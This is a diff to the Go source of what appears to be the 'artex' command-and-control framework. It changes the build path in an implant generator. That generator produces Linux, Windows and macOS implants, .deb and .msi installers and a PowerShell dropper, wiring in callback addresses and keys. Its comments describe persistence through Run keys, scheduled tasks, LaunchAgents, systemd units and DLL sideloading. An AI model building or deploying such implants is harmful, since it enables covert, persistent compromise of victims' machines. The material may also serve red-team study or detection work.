@@ -422,10 +422,10 @@ func NewID() string {
 // .deb, msitools (wixl) assembles .msi, and the rest are written directly.
 func implantSpecs() []ImplantArtifact {
 	return []ImplantArtifact{
-		{Kind: "elf", OS: OSLinux, Ext: ".elf", Filename: "artex_implant_{id}_linux_{arch}.elf", Comment: "Linux ELF binary (statically linked; persistence via ~/.config/systemd or /etc/rc.local)", Build: "GOOS=linux GOARCH={arch} go build -o {out} ./cmd/implant"},
-		{Kind: "pe", OS: OSWindows, Ext: ".exe", Filename: "artex_implant_{id}_windows_{arch}.exe", Comment: "Windows PE executable (persistence via HKCU Run key + scheduled task)", Build: "GOOS=windows GOARCH={arch} go build -o {out} ./cmd/implant"},
-		{Kind: "dll", OS: OSWindows, Ext: ".dll", Filename: "artex_implant_{id}_windows_{arch}.dll", Comment: "Windows DLL (export DllInstall; sideload into a user-writable app dir)", Build: "GOOS=windows GOARCH={arch} go build -buildmode=c-shared -o {out} ./cmd/implant"},
-		{Kind: "macho", OS: OSDarwin, Ext: ".macho", Filename: "artex_implant_{id}_darwin_{arch}", Comment: "macOS Mach-O binary (persistence via LaunchAgent ~/Library/LaunchAgents)", Build: "GOOS=darwin GOARCH={arch} go build -o {out} ./cmd/implant"},
+		{Kind: "elf", OS: OSLinux, Ext: ".elf", Filename: "artex_implant_{id}_linux_{arch}.elf", Comment: "Linux ELF binary (statically linked; persistence via ~/.config/systemd or /etc/rc.local)", Build: "GOOS=linux GOARCH={arch} go build -o {out} ./implant/payload"},
+		{Kind: "pe", OS: OSWindows, Ext: ".exe", Filename: "artex_implant_{id}_windows_{arch}.exe", Comment: "Windows PE executable (persistence via HKCU Run key + scheduled task)", Build: "GOOS=windows GOARCH={arch} go build -o {out} ./implant/payload"},
+		{Kind: "dll", OS: OSWindows, Ext: ".dll", Filename: "artex_implant_{id}_windows_{arch}.dll", Comment: "Windows DLL (export DllInstall; sideload into a user-writable app dir)", Build: "GOOS=windows GOARCH={arch} go build -buildmode=c-shared -o {out} ./implant/payload"},
+		{Kind: "macho", OS: OSDarwin, Ext: ".macho", Filename: "artex_implant_{id}_darwin_{arch}", Comment: "macOS Mach-O binary (persistence via LaunchAgent ~/Library/LaunchAgents)", Build: "GOOS=darwin GOARCH={arch} go build -o {out} ./implant/payload"},
 		{Kind: "deb", OS: OSLinux, Ext: ".deb", Filename: "artex_implant_{id}_{arch}.deb", Comment: "Debian package: installs /usr/lib/artex/implant and a systemd unit; maint script enables it", Build: "dpkg-deb --build {staging} {out}"},
 		{Kind: "msi", OS: OSWindows, Ext: ".msi", Filename: "artex_implant_{id}.msi", Comment: "MSI installer: installs the exe and adds the HKCU Run entry", Build: "wixl -o {out} {wxs}"},
 		{Kind: "ps1", OS: OSWindows, Ext: ".ps1", Filename: "artex_implant_{id}.ps1", Comment: "PowerShell dropper: downloads the exe and registers persistence (Run key + schtasks)", Build: "write {out}"},
@@ -543,7 +543,7 @@ func RenderImplant(spec ImplantSpec) (ImplantBuild, error) {
 		b.Source = renderRaw(s)
 	case "elf":
 		b.LinuxScript = renderLinuxBuild(s, "linux")
-		b.Command = "GOOS=linux GOARCH=" + s.Arch + " CALLBACK=" + s.Callback + " FALLBACK_CALLBACK=" + s.Fallback + " IMPLANT_ID=" + s.ID + " SLEEP=" + itoa(s.Sleep) + " KEY=" + s.Key + " go build -o " + b.Filename + " ./cmd/implant"
+		b.Command = "GOOS=linux GOARCH=" + s.Arch + " CALLBACK=" + s.Callback + " FALLBACK_CALLBACK=" + s.Fallback + " IMPLANT_ID=" + s.ID + " SLEEP=" + itoa(s.Sleep) + " KEY=" + s.Key + " go build -o " + b.Filename + " ./implant/payload"
 	}
 	switch s.Kind {
 	case "pe", "dll", "macho", "deb", "msi":
@@ -726,7 +726,7 @@ func renderLinuxBuild(s ImplantSpec, goos string) string {
 set -e
 export GOOS=%s GOARCH=%s
 export CALLBACK=%s FALLBACK_CALLBACK=%s IMPLANT_ID=%s SLEEP=%d KEY=%s
-go build -o %s ./cmd/implant
+go build -o %s ./implant/payload
 # persistence: install as a user systemd unit (no root) or cron entry
 `, s.OS, s.Arch, s.Callback, s.ID, "linux", s.Arch, s.Callback, s.Fallback, s.ID, s.Sleep, s.Key, ImplantFilename(s))
 }
@@ -736,7 +736,7 @@ func renderWindowsBuild(s ImplantSpec) string {
 	return fmt.Sprintf(`# Build the Windows implant: GOOS=windows GOARCH=%s callback=%s id=%s
 $env:GOOS = 'windows'; $env:GOARCH = '%s'
 $env:CALLBACK = '%s'; $env:FALLBACK_CALLBACK = '%s'; $env:IMPLANT_ID = '%s'; $env:SLEEP = '%d'; $env:KEY = '%s'
-go build -o %s ./cmd/implant
+go build -o %s ./implant/payload
 `, s.Arch, s.Callback, s.ID, s.Arch, s.Callback, s.Fallback, s.ID, s.Sleep, s.Key, ImplantFilename(s))
 }
 
@@ -757,7 +757,7 @@ Maintainer: artex <artex@localhost>
 Description: artex C2 implant %s
 EOF
 GOOS=linux GOARCH=%s CALLBACK="$CALLBACK" IMPLANT_ID="$ID" SLEEP=%d KEY="$KEY" \
-  go build -o "$ROOT/usr/lib/artex/implant" ./cmd/implant
+  go build -o "$ROOT/usr/lib/artex/implant" ./implant/payload
 cat > "$ROOT/etc/systemd/system/artex-implant.service" <<EOF
 [Unit]
 Description=artex implant
